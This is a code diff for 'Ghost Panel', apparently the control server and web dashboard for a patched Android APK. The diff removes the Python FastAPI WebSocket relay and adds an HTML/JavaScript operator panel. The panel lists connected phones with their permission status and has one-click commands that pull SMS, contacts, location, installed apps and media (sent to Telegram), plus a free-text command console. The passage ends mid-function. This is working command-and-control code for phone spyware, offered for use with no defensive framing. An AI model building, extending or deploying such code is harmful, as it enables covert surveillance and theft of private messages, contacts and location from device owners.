@@ -1,337 +1,672 @@
-"""
-Ghost Panel server  v2
-Protocol 100% matched to the patched APK (WebSocketClient.java).
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Ghost Panel</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<style>
+  :root{
+    --bg:#0b0f14; --bg2:#111721; --line:#1e2a38; --fg:#d7e3ee; --dim:#7d90a4;
+    --ok:#22c98a; --bad:#ff5c6c; --warn:#f5a524; --acc:#38bdf8;
+  }
+  *{box-sizing:border-box}
+  html,body{margin:0;padding:0}
+  body{
+    background:var(--bg); color:var(--fg); font:13px/1.45 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+    -webkit-text-size-adjust:100%;
+  }
+  header.top{
+    position:sticky; top:0; z-index:20; display:flex; flex-wrap:wrap; gap:8px; align-items:center;
+    padding:10px 12px; background:rgba(11,15,20,.94); border-bottom:1px solid var(--line);
+    backdrop-filter:blur(6px);
+  }
+  .brand{font-weight:700; letter-spacing:.5px; font-size:14px}
+  .pill{
+    font-size:11px; padding:3px 9px; border-radius:999px; border:1px solid var(--line);
+    color:var(--dim); white-space:nowrap;
+  }
+  .pill.ok{color:#04150e; background:var(--ok); border-color:var(--ok); font-weight:700}
+  .pill.warn{color:#1a1200; background:var(--warn); border-color:var(--warn); font-weight:700}
+  .pill.bad{color:#fff; background:var(--bad); border-color:var(--bad); font-weight:700}
+  .spacer{flex:1}
+  main{padding:12px; max-width:1180px; margin:0 auto}
+  .empty{
+    border:1px dashed var(--line); border-radius:10px; padding:26px 16px; text-align:center;
+    color:var(--dim); font-size:12px;
+  }
+  .card{
+    border:1px solid var(--line); background:linear-gradient(180deg,#0f1620,#0c1219);
+    border-radius:12px; margin-bottom:14px; overflow:hidden;
+  }
+  .card.off{opacity:.45; filter:grayscale(.5)}
+  .card > .head{padding:11px 12px 8px; border-bottom:1px solid var(--line)}
+  .card .title{display:flex; gap:8px; align-items:center; flex-wrap:wrap; font-weight:700; color:#eaf3fb; font-size:13px}
+  .card .meta{color:var(--dim); font-size:11px; margin-top:3px}
+  .chips{display:flex; flex-wrap:wrap; gap:5px; margin-top:8px}
+  .chip{font-size:10.5px; padding:2px 8px; border-radius:999px; border:1px solid var(--line); color:var(--dim)}
+  .chip.on{background:rgba(34,201,138,.14); border-color:rgba(34,201,138,.5); color:#6ff0b8}
+  .chip.off{background:rgba(255,92,108,.12); border-color:rgba(255,92,108,.45); color:#ffa7b0}
+  .body{padding:10px 12px 12px}
+  .btns{display:flex; flex-wrap:wrap; gap:6px}
+  button{
+    font:inherit; font-size:11.5px; padding:7px 10px; border-radius:8px; cursor:pointer;
+    border:1px solid var(--line); background:#141d28; color:var(--fg); transition:.12s;
+  }
+  button:hover:not(:disabled){border-color:var(--acc); color:#bfe8ff}
+  button:active:not(:disabled){transform:translateY(1px)}
+  button:disabled{opacity:.4; cursor:not-allowed}
+  button.go{border-color:rgba(56,189,248,.55); color:#9adcff}
+  .row{display:flex; gap:6px; align-items:center; margin-top:8px; flex-wrap:wrap}
+  .row label{color:var(--dim); font-size:11px}
+  input[type=number],input[type=text]{
+    font:inherit; font-size:11.5px; background:#0a1017; color:var(--fg);
+    border:1px solid var(--line); border-radius:8px; padding:6px 8px; min-width:0;
+  }
+  input:focus{outline:none; border-color:var(--acc)}
+  .console{display:flex; gap:6px; margin-top:8px}
+  .console input{flex:1}
+  .out{margin-top:10px; border-top:1px dashed var(--line); padding-top:8px}
+  .grp{margin-bottom:10px}
+  .grp .gh{
+    display:flex; gap:8px; align-items:center; flex-wrap:wrap;
+    font-size:11px; color:var(--acc); padding-bottom:4px;
+  }
+  .grp .gh .st{color:var(--dim); font-size:10.5px}
+  .grp .gh .st.ok{color:var(--ok)}
+  .grp .gh .st.err{color:var(--bad)}
+  .grp .gb{max-height:340px; overflow:auto; background:#070b10; border:1px solid #131c26; border-radius:8px; padding:8px}
+  .ln{white-space:pre-wrap; word-break:break-word; padding:1px 0; font-size:11.5px}
+  .ln.k{color:var(--fg)}
+  .ln.d{color:var(--dim)}
+  .ln.e{color:var(--bad)}
+  .ln.g{color:var(--ok)}
+  .ln.c{color:var(--acc)}
+  .logbox{border:1px solid var(--line); border-radius:12px; overflow:hidden; margin-top:6px}
+  .logbox .lh{display:flex; gap:6px; align-items:center; padding:8px 10px; border-bottom:1px solid var(--line); background:#0f1620}
+  .logbox .lh .t{font-size:11.5px; color:var(--dim); flex:1}
+  #logs{height:300px; overflow:auto; padding:8px 10px; background:#05080c}
+  #logs .ln{font-size:11px; color:#9fb2c4}
+  .banner{
+    margin:0 0 12px; padding:10px 12px; border-radius:10px; font-size:12px;
+    border:1px solid rgba(245,165,36,.5); background:rgba(245,165,36,.1); color:#ffd28a;
+    display:none; gap:8px; align-items:center; flex-wrap:wrap;
+  }
+  .banner.show{display:flex}
+  @media (max-width:560px){
+    main{padding:9px}
+    .card .title{font-size:12.5px}
+    .btns button{flex:1 1 calc(50% - 6px)}
+  }
+</style>
+</head>
+<body>
 
-Client -> server (APK side):
-  {"type":"client_connected","id":...,"info":{model,android,brand},"permissions":{...},"shell":bool}
-  {"type":"permissions","clientId":...,"permissions":{...}}
-  {"type":"response","clientId":...,"command":...,"output":"..."}
-  {"type":"response","clientId":...,"command":...,"chunk":N,"total":N,"done":bool,"output":"[..]"}
-  {"type":"pong"}
+<header class="top">
+  <div class="brand">👻 GHOST PANEL</div>
+  <div class="pill" id="status">connecting…</div>
+  <div class="pill" id="count">0 devices</div>
+  <div class="spacer"></div>
+  <div class="pill" id="srvup">server –</div>
+</header>
 
-Server -> client:
-  {"type":"server_ping"}      (APK replies pong)
-  {"type":"command","command":"get_sms","limit":100}
+<main>
+  <div class="banner" id="authbanner">
+    <span>Panel token required.</span>
+    <input type="text" id="tokeninput" placeholder="PANEL_TOKEN" autocomplete="off">
+    <button class="go" id="tokensave">Save &amp; connect</button>
+  </div>
 
-Server -> panel:
-  {"type":"snapshot","clients":[...]}     every SNAPSHOT_INTERVAL sec  <- online state ka source of truth
-  {"type":"client_connected"|"client_disconnected", ...}
-  {"type":"response", ...}                forwarded as-is
-  {"type":"server_status",...}
-"""
+  <div id="cards"></div>
+  <div class="empty" id="empty">No device online. APK kholo → Shizuku grant → yahan dikhega.</div>
 
-from __future__ import annotations
+  <div class="logbox">
+    <div class="lh">
+      <span class="t">Panel log</span>
+      <button id="clearlog">Clear</button>
+      <button id="dllog">⬇ Download</button>
+    </div>
+    <div id="logs"></div>
+  </div>
+</main>
 
-import asyncio
-import json
-import os
-import time
-from typing import Dict, List, Optional
+<script>
+(function () {
+  "use strict";
 
-from fastapi import FastAPI, WebSocket, WebSocketDisconnect
-from fastapi.responses import FileResponse, JSONResponse
+  /* ============================================================
+     Ek hi jagah pe command list — APK me naam badle to yahan badlo.
+     Abhi ye 8 hi APK ke WebSocketClient.java me hain.
+     ============================================================ */
+  var COMMANDS = [
+    { cmd: "get_device_info",   label: "📱 Device Info" },
+    { cmd: "get_battery",       label: "🔋 Battery" },
+    { cmd: "get_location",      label: "📍 Location" },
+    { cmd: "get_contacts",      label: "👥 Contacts" },
+    { cmd: "get_sms",           label: "✉️ SMS",        limit: 100 },
+    { cmd: "get_media",         label: "🖼️ Media→TG",   limit: 30  },
+    { cmd: "get_installed_apps",label: "📦 Apps" },
+    { cmd: "ping",              label: "📶 Ping" }
+  ];
 
-# ---------------- tuning (env override = test friendly) ----------------
-PING_INTERVAL = float(os.environ.get("PING_INTERVAL", "25"))   # silence before app-level ping
-PING_MAX_MISSED = int(os.environ.get("PING_MAX_MISSED", "2"))  # unanswered pings -> drop socket
-CLIENT_TTL = float(os.environ.get("CLIENT_TTL", "50"))         # GHOST FIX: itna silence = lease dead = offline
-SNAPSHOT_INTERVAL = float(os.environ.get("SNAPSHOT_INTERVAL", "20"))
-PANEL_TOKEN = os.environ.get("PANEL_TOKEN", "").strip()
-MAX_ITEMS_PER_MSG = 2_000_000  # refuse absurd payloads
+  var HB_MS = 25000;        // admin heartbeat
+  var DEAD_MS = 75000;      // itne time koi message nahi -> socket half open, force reconnect
+  var GROUP_REUSE_MS = 4000;// same command ka burst ek group me
+  var MAX_LOG_LINES = 900;
+  var LOG_TEXT_CAP = 4000;  // download ke liye
 
-BASE_DIR = os.path.dirname(os.path.abspath(__file__))
-DASHBOARD = os.path.join(BASE_DIR, "index.html")
-STARTED_AT = time.time()
+  var el = {
+    status: document.getElementById("status"),
+    count: document.getElementById("count"),
+    srvup: document.getElementById("srvup"),
+    cards: document.getElementById("cards"),
+    empty: document.getElementById("empty"),
+    logs: document.getElementById("logs"),
+    banner: document.getElementById("authbanner"),
+    tokeninput: document.getElementById("tokeninput")
+  };
 
-app = FastAPI(title="Ghost Panel")
+  var cards = new Map();      // id -> card object
+  var ws = null;
+  var token = (new URLSearchParams(location.search).get("t") || localStorage.getItem("panel_token") || "");
+  var attempts = 0;
+  var hbTimer = null, deadTimer = null, lastIncoming = 0;
+  var authBlocked = false;
 
-clients: Dict[str, "Client"] = {}
-admins: List["Admin"] = []
+  /* ---------------- logging (batched, escaping-safe) ---------------- */
+  var logQueue = [], logScheduled = false, logText = [];
 
+  function stamp() {
+    var d = new Date();
+    return ("0" + d.getHours()).slice(-2) + ":" + ("0" + d.getMinutes()).slice(-2) + ":" + ("0" + d.getSeconds()).slice(-2);
+  }
+  function log(msg) {
+    var line = "[" + stamp() + "] " + msg;
+    logQueue.push(line);
+    logText.push(line);
+    if (logText.length > LOG_TEXT_CAP) logText.splice(0, logText.length - LOG_TEXT_CAP);
+    if (!logScheduled) { logScheduled = true; setTimeout(flushLog, 80); }
+  }
+  function flushLog() {
+    logScheduled = false;
+    if (!logQueue.length) return;
+    var nearBottom = el.logs.scrollHeight - el.logs.scrollTop - el.logs.clientHeight < 90;
+    var frag = document.createDocumentFragment();
+    while (logQueue.length) {
+      var d = document.createElement("div");
+      d.className = "ln";
+      d.textContent = logQueue.shift();
+      frag.appendChild(d);
+    }
+    el.logs.appendChild(frag);
+    while (el.logs.childElementCount > MAX_LOG_LINES) el.logs.removeChild(el.logs.firstElementChild);
+    if (nearBottom) el.logs.scrollTop = el.logs.scrollHeight;
+  }
 
-# ---------------- models ----------------
-class Client:
-    def __init__(self, cid: str, ws: WebSocket):
-        self.id = cid
-        self.ws = ws
-        self.info: dict = {}
-        self.permissions: dict = {}
-        self.connected_at = time.time()
-        self.last_seen = time.time()
-        self.missed = 0
-        self.lock = asyncio.Lock()
+  /* ---------------- status ---------------- */
+  function setStatus(text, cls) {
+    el.status.textContent = text;
+    el.status.className = "pill" + (cls ? " " + cls : "");
+  }
+  function setCount(n) {
+    el.count.textContent = n + (n === 1 ? " device" : " devices");
+    el.count.className = "pill" + (n ? " ok" : "");
+  }
 
-    async def send(self, payload: dict) -> bool:
-        try:
-            async with self.lock:
-                await self.ws.send_text(json.dumps(payload, ensure_ascii=False))
-            return True
-        except Exception:
-            return False
+  /* ---------------- connection ---------------- */
+  function connect() {
+    if (authBlocked) return;
+    if (ws && (ws.readyState === 0 || ws.readyState === 1)) return;
 
-    def public(self) -> dict:
-        return {
-            "id": self.id,
-            "info": self.info,
-            "permissions": self.permissions,
-            "connected_at": self.connected_at,
-            "last_seen": self.last_seen,
-            "uptime_s": round(time.time() - self.connected_at, 1),
-        }
+    var proto = location.protocol === "https:" ? "wss:" : "ws:";
+    var url = proto + "//" + location.host + "/admin-ws" + (token ? "?token=" + encodeURIComponent(token) : "");
+    setStatus("connecting…", "warn");
 
+    try { ws = new WebSocket(url); } catch (e) { setStatus("bad url", "bad"); return; }
 
-class Admin:
-    def __init__(self, ws: WebSocket):
-        self.ws = ws
-        self.lock = asyncio.Lock()
+    ws.onopen = function () {
+      attempts = 0;
+      lastIncoming = Date.now();
+      setStatus("connected", "ok");
+      startTimers();
+      log("panel connected");
+    };
 
-    async def send(self, payload: dict) -> bool:
-        try:
-            async with self.lock:
-                await self.ws.send_text(json.dumps(payload, ensure_ascii=False))
-            return True
-        except Exception:
-            return False
+    ws.onclose = function (ev) {
+      stopTimers();
+      if (ev && ev.code === 4003) {
+        authBlocked = true;
+        el.banner.classList.add("show");
+        el.tokeninput.value = token || "";
+        setStatus("auth failed", "bad");
+        log("auth rejected (4003) — token daalo");
+        return;
+      }
+      setStatus("reconnecting…", "warn");
+      var delay = Math.min(15000, Math.round(700 * Math.pow(1.7, Math.min(attempts, 6))));
+      attempts++;
+      setTimeout(connect, delay);
+    };
 
+    ws.onerror = function () { /* onclose handles it */ };
 
-def snapshot_payload() -> dict:
-    return {
-        "type": "snapshot",
-        "ts": time.time(),
-        "server_uptime_s": round(time.time() - STARTED_AT, 1),
-        "count": len(clients),
-        "clients": [c.public() for c in clients.values()],
+    ws.onmessage = function (ev) {
+      lastIncoming = Date.now();
+      var d;
+      try { d = JSON.parse(ev.data); } catch (e) { return; }
+      handle(d);
+    };
+  }
+
+  function startTimers() {
+    stopTimers();
+    hbTimer = setInterval(function () {
+      if (ws && ws.readyState === 1) ws.send(JSON.stringify({ type: "admin_ping" }));
+    }, HB_MS);
+
+    // half-open socket watchdog: pong/traffic nahi aaya to socket ko mar do
+    deadTimer = setInterval(function () {
+      if (ws && ws.readyState === 1 && Date.now() - lastIncoming > DEAD_MS) {
+        log("server silent " + Math.round(DEAD_MS / 1000) + "s — reconnecting");
+        try { ws.close(); } catch (e) {}
+      }
+    }, 10000);
+  }
+  function stopTimers() {
+    if (hbTimer) { clearInterval(hbTimer); hbTimer = null; }
+    if (deadTimer) { clearInterval(deadTimer); deadTimer = null; }
+  }
+
+  function sendRaw(obj) {
+    if (ws && ws.readyState === 1) { ws.send(JSON.stringify(obj)); return true; }
+    log("not connected — send skipped");
+    return false;
+  }
+
+  /* ---------------- message router ---------------- */
+  var pending = {}; // key -> ts
+
+  function handle(d) {
+    if (!d || !d.type) return;
+
+    if (d.type === "snapshot") { reconcile(d); return; }
+    if (d.type === "admin_pong" || d.type === "server_status") {
+      if (d.type === "server_status") el.srvup.textContent = "server up " + fmtDur(d.uptime_s);
+      return;
+    }
+    if (d.type === "auth_required") { authBlocked = true; el.banner.classList.add("show"); return; }
+
+    if (d.type === "client_connected") { log("✅ online: " + d.id); upsertCard(d, true); return; }
+    if (d.type === "client_disconnected") { log("❌ offline: " + d.id); dropCard(d.id); return; }
+
+    if (d.type === "error") {
+      log("⚠ server: " + (d.message || "error") + (d.targetId ? " [" + d.targetId + "]" : ""));
+      return;
     }
 
+    if (d.clientId && d.permissions) { var c = cards.get(d.clientId); if (c) { c.permissions = d.permissions; paintChips(c); } return; }
 
-async def broadcast_admins(payload: dict, skip: Optional[Admin] = None) -> None:
-    dead = []
-    for a in list(admins):
-        if a is skip:
-            continue
-        if not await a.send(payload):
-            dead.append(a)
-    for a in dead:
-        if a in admins:
-            admins.remove(a)
+    if (d.clientId && (d.output !== undefined || d.type === "response")) {
+      var card = cards.get(d.clientId);
+      if (!card) { card = upsertCard({ id: d.clientId, info: {}, permissions: {} }, false); }
+      if (d.clientId) card.lastSeen = Date.now();
+      handleResponse(card, d);
+    }
+  }
 
+  /* ---------------- snapshot = source of truth for ONLINE ---------------- */
+  function reconcile(snap) {
+    var seen = {};
+    var list = snap.clients || [];
+    for (var i = 0; i < list.length; i++) {
+      seen[list[i].id] = true;
+      upsertCard(list[i], false);
+    }
+    cards.forEach(function (c, id) { if (!seen[id]) dropCard(id); });
+    setCount(list.length);
+    if (typeof snap.server_uptime_s === "number") el.srvup.textContent = "server up " + fmtDur(snap.server_uptime_s);
+  }
 
-# ---------------- background snapshot loop ----------------
-async def _snapshot_loop() -> None:
-    while True:
-        await asyncio.sleep(SNAPSHOT_INTERVAL)
-        if admins:
-            await broadcast_admins(snapshot_payload())
+  /* ---------------- card ---------------- */
+  function upsertCard(data, isEvent) {
+    var id = String(data.id);
+    var card = cards.get(id);
 
+    if (!card) {
+      card = buildCard(id);
+      cards.set(id, card);
+      el.cards.appendChild(card.root);
+      if (isEvent) log("new device card: " + id);
+    }
 
-# ---------------- GHOST FIX: lease reaper ----------------
-# APK har 15 sec {"type":"hb"} bhejta hai. Koi bhi wajah se device chup ho jaye
-# (uninstall, force-kill, network gayab) to CLIENT_TTL ke baad card turant offline.
-async def _reaper_loop() -> None:
-    while True:
-        await asyncio.sleep(10)
-        now = time.time()
-        expired = [cid for cid, c in list(clients.items())
-                   if now - c.last_seen > CLIENT_TTL]
-        for cid in expired:
-            c = clients.pop(cid, None)
-            if c is None:
-                continue
-            print(f"[!] client {cid} lease expired ({int(now - c.last_seen)}s silent)")
-            try:
-                await c.ws.close(code=4003)
-            except Exception:
-                pass
-            await broadcast_admins({"type": "client_disconnected", "id": cid})
-        if expired and admins:
-            await broadcast_admins(snapshot_payload())
+    card.info = data.info || card.info || {};
+    card.permissions = data.permissions || card.permissions || {};
+    card.connectedAt = data.connected_at || card.connectedAt;
+    card.uptimeS = data.uptime_s;
+    card.lastSeen = Date.now();
 
+    var model = card.info.model || "?";
+    var android = card.info.android || "?";
+    var brand = card.info.brand || "";
+    card.meta.textContent = model + " • Android " + android + (brand ? " • " + brand : "") +
+      (typeof card.uptimeS === "number" ? " • up " + fmtDur(card.uptimeS) : "");
+    paintChips(card);
+    updateEmptyState();
+    return card;
+  }
 
-@app.on_event("startup")
-async def _startup() -> None:
-    asyncio.create_task(_snapshot_loop())
-    asyncio.create_task(_reaper_loop())
+  function paintChips(card) {
+    var p = card.permissions || {};
+    var defs = [
+      ["contacts", "Contacts"], ["location", "Location"],
+      ["sms", "SMS"], ["media", "Media"], ["shell", "Shizuku shell"]
+    ];
+    card.chips.textContent = "";
+    for (var i = 0; i < defs.length; i++) {
+      var on = !!p[defs[i][0]];
+      var s = document.createElement("span");
+      s.className = "chip " + (on ? "on" : "off");
+      s.textContent = defs[i][1] + (on ? " ✓" : " ✗");
+      card.chips.appendChild(s);
+    }
+  }
 
+  function buildCard(id) {
+    var root = document.createElement("article");
+    root.className = "card";
+    root.dataset.id = id;
 
-# ---------------- http ----------------
-@app.get("/")
-async def index():
-    return FileResponse(DASHBOARD, headers={"Cache-Control": "no-store"})
+    var head = document.createElement("div"); head.className = "head";
+    var title = document.createElement("div"); title.className = "title";
+    var dot = document.createElement("span"); dot.textContent = "📱"; dot.className = "d";
+    var nameEl = document.createElement("span"); nameEl.textContent = id;
+    title.appendChild(dot); title.appendChild(nameEl);
 
+    var meta = document.createElement("div"); meta.className = "meta"; meta.textContent = "…";
+    var chips = document.createElement("div"); chips.className = "chips";
+    head.appendChild(title); head.appendChild(meta); head.appendChild(chips);
 
-@app.get("/health")
-async def health():
-    """Uptime pinger (cron-job.org / UptimeRobot) isi ko hit kare -> Render sleep nahi karega."""
-    now = time.time()
-    return JSONResponse({
-        "ok": True,
-        "clients": len(clients),
-        "admins": len(admins),
-        "uptime_s": round(now - STARTED_AT, 1),
-        "now": int(now),
-        "client_ids": list(clients.keys()),
-        "last_seen": {cid: int(c.last_seen) for cid, c in clients.items()},
-    })
+    var body = document.createElement("div"); body.className = "body";
 
+    var btns = document.createElement("div"); btns.className = "btns";
+    var card = {
+      id: id, root: root, meta: meta, chips: chips, out: null,
+      info: {}, permissions: {}, groups: {}, lastSeen: Date.now(), uptimeS: 0
+    };
 
-# ---------------- android side ----------------
-@app.websocket("/client-ws")
-async def client_ws(ws: WebSocket):
-    await ws.accept()
-    try:
-        first = await asyncio.wait_for(ws.receive_text(), timeout=15)
-        msg = json.loads(first)
-    except Exception:
-        try:
-            await ws.close(code=4001)
-        except Exception:
-            pass
-        return
+    for (var i = 0; i < COMMANDS.length; i++) {
+      (function (spec) {
+        var b = document.createElement("button");
+        b.textContent = spec.label;
+        b.onclick = function () {
+          var payload = { targetId: id, command: spec.cmd };
+          if (spec.limit) {
+            var inp = card.root.querySelector('input[data-limit="' + spec.cmd + '"]');
+            var v = inp ? parseInt(inp.value, 10) : NaN;
+            if (!isNaN(v) && v > 0) payload.limit = Math.min(v, 500);
+          }
+          fire(card, spec.cmd, payload);
+        };
+        btns.appendChild(b);
+      })(COMMANDS[i]);
+    }
 
-    if msg.get("type") != "client_connected" or not msg.get("id"):
-        # handshake nahi hua -> clients[None] wala bug yahi se aata tha
-        try:
-            await ws.close(code=4001)
-        except Exception:
-            pass
-        return
+    var limits = document.createElement("div"); limits.className = "row";
+    for (var j = 0; j < COMMANDS.length; j++) {
+      if (!COMMANDS[j].limit) continue;
+      var lab = document.createElement("label");
+      lab.textContent = COMMANDS[j].cmd + " limit";
+      var inp = document.createElement("input");
+      inp.type = "number"; inp.min = "1"; inp.max = "500"; inp.value = String(COMMANDS[j].limit);
+      inp.dataset.limit = COMMANDS[j].cmd;
+      inp.style.width = "68px";
+      limits.appendChild(lab); limits.appendChild(inp);
+    }
 
-    cid = str(msg["id"])
-    c = Client(cid, ws)
-    c.info = msg.get("info") or {}
-    c.permissions = msg.get("permissions") or {}
-    if "shell" in msg and "shell" not in c.permissions:
-        c.permissions["shell"] = bool(msg.get("shell"))
+    var consoleRow = document.createElement("div"); consoleRow.className = "console";
+    var cmdIn = document.createElement("input");
+    cmdIn.type = "text"; cmdIn.placeholder = "custom command (e.g. ping)";
+    var cmdBtn = document.createElement("button");
+    cmdBtn.textContent = "Send";
+    cmdBtn.className = "go";
+    cmdBtn.onclick = function () {
+      var v = (cmdIn.value || "").trim();
+      if (!v) return;
+      fire(card, v, { targetId: id, command: v });
+      cmdIn.value = "";
+    };
+    cmdIn.addEventListener("keydown", function (e) { if (e.key === "Enter") cmdBtn.click(); });
+    consoleRow.appendChild(cmdIn); consoleRow.appendChild(cmdBtn);
 
-    old = clients.get(cid)
-    clients[cid] = c
-    if old is not None and old.ws is not ws:
-        # same device id ka purana socket band karo (duplicate cards se bachne ke liye)
-        try:
-            await old.ws.close(code=4002)
-        except Exception:
-            pass
+    var out = document.createElement("div"); out.className = "out";
+    card.out = out;
 
-    await broadcast_admins({"type": "client_connected", **c.public()})
-    print(f"[+] client online: {cid} ({len(clients)} total)")
+    body.appendChild(btns);
+    if (limits.childElementCount) body.appendChild(limits);
+    body.appendChild(consoleRow);
+    body.appendChild(out);
 
-    try:
-        while True:
-            try:
-                raw = await asyncio.wait_for(ws.receive_text(), timeout=PING_INTERVAL)
-            except asyncio.TimeoutError:
-                c.missed += 1
-                if c.missed > PING_MAX_MISSED:
-                    # do ping ka jawab nahi -> socket half-dead, hata do
-                    print(f"[!] client {cid} unresponsive, dropping")
-                    break
-                if not await c.send({"type": "server_ping"}):
-                    break
-                continue
+    root.appendChild(head);
+    root.appendChild(body);
+    return card;
+  }
 
-            c.missed = 0
-            c.last_seen = time.time()
+  function dropCard(id) {
+    var card = cards.get(id);
+    if (!card) return;
+    cards.delete(id);
+    if (card.root.parentNode) card.root.parentNode.removeChild(card.root);
+    updateEmptyState();
+    setCount(cards.size);
+  }
 
-            try:
-                m = json.loads(raw)
-            except Exception:
-                print(f"[!] bad json from {cid}: {raw[:120]}")
-                continue
+  function updateEmptyState() {
+    el.empty.style.display = cards.size ? "none" : "block";
+    setCount(cards.size);
+  }
 
-            t = m.get("type")
-            if t == "pong":
-                continue
-            if t == "hb":
-                # lease renew ho gaya (last_seen upar update hua) — panel ko bhejne ki zarurat nahi
-                continue
-            if t == "permissions":
-                c.permissions = m.get("permissions") or c.permissions
-                if "shell" in m:
-                    c.permissions["shell"] = bool(m["shell"])
-                await broadcast_admins({"type": "permissions", **c.public()})
-                continue
+  /* ---------------- firing a command ---------------- */
+  function fire(card, cmd, payload) {
+    if (!sendRaw(payload)) return;
+    pending[card.id + "|" + cmd] = Date.now();
+    log("➡ " + cmd + " → " + card.id);
+    setTimeout(function () {
+      var t = pending[card.id + "|" + cmd];
+      if (t && Date.now() - t >= 20000) {
+        delete pending[card.id + "|" + cmd];
+        var g = card.groups[cmd];
+        if (g) markGroup(g, "no reply 20s", "err");
+        else log("⏳ " + cmd + " → " + card.id + ": 20s me koi reply nahi");
+      }
+    }, 20500);
+  }
 
-            m["clientId"] = cid
-            if not m.get("type"):
-                m["type"] = "response"
-            await broadcast_admins(m)
+  /* ---------------- response rendering ---------------- */
+  function handleResponse(card, d) {
+    var cmd = d.command || "response";
+    if (pending[card.id + "|" + cmd]) delete pending[card.id + "|" + cmd];
 
-    except WebSocketDisconnect:
-        pass
-    except Exception as e:
-        print(f"[!] client {cid} error: {e}")
-    finally:
-        if clients.get(cid) is c:
-            clients.pop(cid, None)
-            await broadcast_admins({"type": "client_disconnected", "id": cid})
-            print(f"[-] client offline: {cid} ({len(clients)} total)")
-            if admins:
-                await broadcast_admins(snapshot_payload())
+    var g = getGroup(card, cmd);
+    var isChunk = typeof d.chunk === "number" && d.chunk > 0;
 
+    if (isChunk) {
+      var items = safeArray(d.output);
+      if (items) {
+        var added = 0;
+        for (var i = 0; i < items.length; i++) {
+          g.items.push(items[i]);
+          added++;
+          if (added >= 400) break;
+        }
+        if (!g.renderScheduled) {
+          g.renderScheduled = true;
+          var gg = g;
+          setTimeout(function () { gg.renderScheduled = false; renderItems(gg, cmd); }, 60);
+        }
+      } else {
+        addLine(g, String(d.output), "d");
+      }
+      if (d.done) {
+        renderItems(g, cmd);
+        markGroup(g, (d.total || g.items.length) + " items", "ok");
+        card.groups[cmd] = null;
+      }
+      return;
+    }
 
-# ---------------- panel side ----------------
-@app.websocket("/admin-ws")
-async def admin_ws(ws: WebSocket):
-    await ws.accept()
-    token = ws.query_params.get("token", "")
-    if PANEL_TOKEN and token != PANEL_TOKEN:
-        await ws.send_text(json.dumps({"type": "auth_required", "message": "bad or missing token"}))
-        try:
-            await ws.close(code=4003)
-        except Exception:
-            pass
-        return
+    // non-chunked
+    if (cmd === "get_media") { addLine(g, String(d.output), "c"); return; }
+    if (cmd === "ping") { addLine(g, "pong ✓", "g"); markGroup(g, "ok", "ok"); card.groups[cmd] = null; return; }
+    if (cmd === "get_installed_apps") {
+      var arr = safeArray(d.output);
+      if (arr) {
+        for (var k = 0; k < arr.length; k++) {
+          var pk = arr[k] && (arr[k].package || arr[k]);
+          addLine(g, String(pk), "k");
+        }
+        markGroup(g, arr.length + " packages", "ok");
+      } else {
+        addLine(g, String(d.output), "k");
+        markGroup(g, "raw", "ok");
+      }
+      card.groups[cmd] = null;
+      return;
+    }
 
-    a = Admin(ws)
-    admins.append(a)
-    await a.send(snapshot_payload())
-    await a.send({"type": "server_status", "uptime_s": round(time.time() - STARTED_AT, 1)})
+    var obj = safeObject(d.output);
+    if (obj) {
+      var keys = Object.keys(obj);
+      for (var z = 0; z < keys.length; z++) addLine(g, keys[z] + ": " + fmt(obj[keys[z]]), "k");
+      markGroup(g, "ok", "ok");
+    } else {
+      var txt = String(d.output == null ? "" : d.output);
+      var bad = /^❌|ERROR/i.test(txt);
+      addLine(g, txt, bad ? "e" : "k");
+      markGroup(g, bad ? "error" : "ok", bad ? "err" : "ok");
+    }
+    card.groups[cmd] = null;
+  }
 
-    try:
-        while True:
-            raw = await ws.receive_text()
-            try:
-                msg = json.loads(raw)
-            except Exception:
-                await a.send({"type": "error", "message": "bad json"})
-                continue
+  function getGroup(card, cmd) {
+    var g = card.groups[cmd];
+    if (g && Date.now() - g.ts < GROUP_REUSE_MS && !g.closed) return g;
+    g = makeGroup(card, cmd);
+    card.groups[cmd] = g;
+    return g;
+  }
 
-            t = msg.get("type")
-            if t == "admin_ping":
-                await a.send({"type": "admin_pong", "ts": time.time()})
-                continue
-            if t == "resync":
-                await a.send(snapshot_payload())
-                continue
+  function makeGroup(card, cmd) {
+    var wrap = document.createElement("div"); wrap.className = "grp";
+    var head = document.createElement("div"); head.className = "gh";
+    var t = document.createElement("span"); t.textContent = "▶ " + cmd;
+    var st = document.createElement("span"); st.className = "st"; st.textContent = "running…";
+    head.appendChild(t); head.appendChild(st);
+    var bodyEl = document.createElement("div"); bodyEl.className = "gb";
+    wrap.appendChild(head); wrap.appendChild(bodyEl);
+    card.out.appendChild(wrap);
 
-            target = msg.get("targetId")
-            if not target:
-                continue
+    var g = { root: wrap, head: head, body: bodyEl, st: st, items: [], rendered: 0, ts: Date.now(), closed: false };
+    wrap.scrollIntoView && 0;
+    return g;
+  }
 
-            c = clients.get(str(target))
-            if c is None:
-                await a.send({"type": "error", "targetId": target, "message": "device offline"})
-                continue
+  function addLine(g, text, cls) {
+    var d = document.createElement("div");
+    d.className = "ln " + (cls || "k");
+    d.textContent = text;
+    g.body.appendChild(d);
+    g.body.scrollTop = g.body.scrollHeight;
+    g.ts = Date.now();
+  }
 
-            fwd = {k: v for k, v in msg.items() if k != "targetId"}
-            fwd.setdefault("type", "command")
-            if not await c.send(fwd):
-                if clients.get(str(target)) is c:
-                    clients.pop(str(target), None)
-                    await broadcast_admins({"type": "client_disconnected", "id": str(target)})
-                await a.send({"type": "error", "targetId": target, "message": "send failed — device dropped"})
+  function markGroup(g, text, cls) {
+    if (!g) return;
+    g.closed = true;
+    g.st.textContent = text;
+    g.st.className = "st " + (cls || "");
+  }
 
-    except WebSocketDisconnect:
-        pass
-    except Exception as e:
-        print(f"[!] admin error: {e}")
-    finally:
-        if a in admins:
-            admins.remove(a)
+  function renderItems(g, cmd) {
+    if (g.rendered >= g.items.length) return;
+    var frag = document.createDocumentFragment();
+    for (var i = g.rendered; i < g.items.length; i++) {
+      var it = g.items[i] || {};
+      var line = "";
+      if (cmd === "get_contacts") {
+        line = (it.index != null ? it.index + ". " : "") + (it.name || "(no name)") + " — " + (it.number || "");
+      } else if (cmd === "get_sms") {
+        var body = String(it.body || "").replace(/\s+/g, " ").slice(0, 160);
+        line = (it.index != null ? it.index + ". " : "") + (it.address || "?") + ": " + body;
+      } else {
+        line = (it.index != null ? it.index + ". " : "") + fmt(it);
+      }
